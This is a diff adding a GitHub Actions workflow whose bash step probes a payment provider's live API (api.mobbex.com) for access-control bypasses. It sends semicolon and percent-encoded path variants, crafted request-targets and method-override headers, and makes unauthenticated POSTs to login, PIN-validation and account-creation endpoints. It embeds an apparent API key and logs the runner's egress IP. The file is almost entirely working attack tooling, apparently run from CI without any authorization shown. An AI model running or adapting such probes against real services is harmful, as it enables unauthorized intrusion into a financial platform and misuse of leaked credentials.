@@ -1,0 +1,48 @@
+name: confuse3-probe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+          K="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          H="https://api.mobbex.com"
+          cls(){
+            local lbl="$1"; shift
+            local out; out=$(curl -s -i -m 18 --path-as-is "$@" 2>/dev/null)
+            local code; code=$(printf '%s' "$out" | head -1 | tr -d '\r')
+            local srv; srv=$(printf '%s' "$out" | grep -i '^server:' | head -1 | tr -d '\r')
+            local body; body=$(printf '%s' "$out" | sed '1,/^\r*$/d' | head -c 110 | tr '\n' ' ')
+            printf '%-50s | %-22s | %-18s | %s\n' "$lbl" "$code" "$srv" "$body"
+          }
+          echo "===== COMBINED encodings (ALB-decode + semicolon) ====="
+          for u in "/%70;/entity" "/p;/%65ntity" "/%2Fp%3B/entity" "/p%3B/entity" \
+                   "/p;/entity" "/p;/entity/" "/p;/" "/p;%2Fentity" "/%70;%2Fentity" \
+                   "/p%2f;/entity" "/p/;/entity" "/p;/;entity" "/p;/entity;x" ; do
+            cls "GET $u" "$H$u"
+          done
+          echo "===== request-target with semicolon / absolute ====="
+          cls "rt /p;/entity on /"    --request-target "/p;/entity" "$H/"
+          cls "rt abs /p;/entity"     --request-target "https://api.mobbex.com/p;/entity" "$H/"
+          cls "rt /p;/sources/token"  --request-target "/p;/sources/token" "$H/"
+          echo "===== POST semicolon + method override ====="
+          out=$(curl -s -i -m 18 --path-as-is -H "x-api-key: $K" -H "content-type: application/json" -X POST "$H/p/entity" -d '{"total":100}' 2>/dev/null)
+          printf '%-50s | %-22s | %s\n' "POST /p/entity (baseline 403?)" "$(printf '%s' "$out"|head -1|tr -d '\r')" "$(printf '%s' "$out"|grep -i '^server:'|head -1|tr -d '\r')"
+          out=$(curl -s -i -m 18 --path-as-is -H "X-HTTP-Method-Override: GET" "$H/p/entity" 2>/dev/null)
+          printf '%-50s | %-22s | %s\n' "GET /p/entity +X-HTTP-Method-Override" "$(printf '%s' "$out"|head -1|tr -d '\r')" "$(printf '%s' "$out"|grep -i '^server:'|head -1|tr -d '\r')"
+          echo "===== does app have a /p mount at all? probe non-/p root handlers ====="
+          for u in "/p" "/p;" "/p;" "/2.0" "/2.0/" "/v1" "/v1/" "/api" "/api/" "/r" "/r/" ; do
+            cls "GET $u" "$H$u"
+          done
+          echo "===== POST /2.0 non-/p (app reachable from big-3?) ====="
+          for u in "/2.0/user/login/passwordless" "/2.0/sessions/validate/pin" "/2.0/user/create" ; do
+            out=$(curl -s -i -m 18 --path-as-is -H "content-type: application/json" -X POST "$H$u" -d '{"email":"x@x.com"}' 2>/dev/null)
+            printf '%-50s | %-22s | %-18s | %s\n' "POST $u" "$(printf '%s' "$out"|head -1|tr -d '\r')" "$(printf '%s' "$out"|grep -i '^server:'|head -1|tr -d '\r')" "$(printf '%s' "$out"|sed '1,/^\r*$/d'|head -c 160|tr '\n' ' ')"
+          done
+          true
